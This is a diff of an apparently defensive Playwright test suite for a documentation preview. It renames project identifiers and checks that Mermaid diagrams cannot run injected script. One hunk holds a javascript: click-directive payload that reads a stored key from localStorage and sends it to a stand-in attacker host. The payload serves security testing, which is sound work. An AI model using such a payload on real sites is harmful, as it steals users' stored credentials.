@@ -61,7 +61,7 @@ import { expect, test } from './studio-fixture';
 // The structural half — that a FUTURE render path could inject post-sanitize DOM the same
 // way and no gate would notice — is `checkRuntimeMarkupSinks` in tools/check-ownership.js.
 
-const SOURCE_KEY = 'lattice-docs-pg-source';
+const SOURCE_KEY = 'feybon-docs-pg-source';
 
 /** Anything this host sees is an exfiltration. Routed (never resolved) so a live vector is
  *  recorded rather than actually sent, and so the run does not depend on DNS — `.invalid`
@@ -97,10 +97,10 @@ async function openDeck(page: import('@playwright/test').Page, mermaidSrc: strin
 	// The REAL Mermaid, from the real CDN the preview names — no stub. A stubbed Mermaid
 	// would make every assertion here vacuous, since Mermaid's own sanitizer IS the subject.
 	const preview = page.frameLocator('#preview');
-	await expect(preview.locator('.lattice')).toBeVisible({ timeout: 40_000 });
+	await expect(preview.locator('.feybon')).toBeVisible({ timeout: 40_000 });
 	// Wait on the runtime's own settle stamp rather than a fixed delay: the fence carries
-	// `data-lattice-settle` once the render resolves either way.
-	await expect(preview.locator('pre[data-lattice-hydrate="mermaid"][data-lattice-settle]').first()).toHaveAttribute('data-lattice-settle', /rendered|error/, {
+	// `data-feybon-settle` once the render resolves either way.
+	await expect(preview.locator('pre[data-feybon-hydrate="mermaid"][data-feybon-settle]').first()).toHaveAttribute('data-feybon-settle', /rendered|error/, {
 		timeout: 40_000,
 	});
 	return probe;
@@ -118,7 +118,7 @@ async function openDeck(page: import('@playwright/test').Page, mermaidSrc: strin
 // style: a mermaid node label is delimited by `"`, so an inner `"` makes Mermaid throw —
 // the diagram never renders, nothing can run, and the arm passes while testing NOTHING.
 // The first cut of this table had exactly that bug in 6 of its then-7 rows, and only the
-// `data-lattice-settle: rendered` assertion below exposed it.
+// `data-feybon-settle: rendered` assertion below exposed it.
 //
 // The oracle is `top.__pwned`, not a network beacon: it detects script EXECUTION directly,
 // and reaching `top` from the preview frame is the actual harm (that is the origin holding
@@ -150,7 +150,7 @@ for (const v of SCRIPT_VECTORS) {
 		// no DOM at all, so "nothing exfiltrated" would be green while testing nothing. Assert
 		// the diagram actually rendered AND that the label's benign half is on screen, so the
 		// payload provably reached the DOM and it is the sanitizer being measured, not the parser.
-		await expect(preview.locator('pre[data-lattice-hydrate="mermaid"][data-lattice-settle]').first()).toHaveAttribute('data-lattice-settle', 'rendered');
+		await expect(preview.locator('pre[data-feybon-hydrate="mermaid"][data-feybon-settle]').first()).toHaveAttribute('data-feybon-settle', 'rendered');
 		await expect(preview.locator('svg foreignObject').filter({ hasText: 'one' }).first()).toBeAttached();
 
 		// Some shapes only fire on interaction; drive that too rather than calling an
@@ -175,7 +175,7 @@ for (const v of SCRIPT_VECTORS) {
 // Under `loose`, `click A href "javascript:…"` renders as `<a xlink:href="javascript:…">`
 // inside the SVG, and clicking the node executes it in the preview's origin.
 test('a mermaid click directive cannot run javascript: in the preview frame', async ({ page }) => {
-	const js = `javascript:top.location='https://${ATTACKER}/steal?k='+encodeURIComponent(localStorage.getItem('lattice-db-or-key')||'')`;
+	const js = `javascript:top.location='https://${ATTACKER}/steal?k='+encodeURIComponent(localStorage.getItem('feybon-db-or-key')||'')`;
 	const probe = await openDeck(page, `flowchart TD\n  A[Open the full report]\n  click A href "${js}" "Open"`);
 
 	const preview = page.frameLocator('#preview');
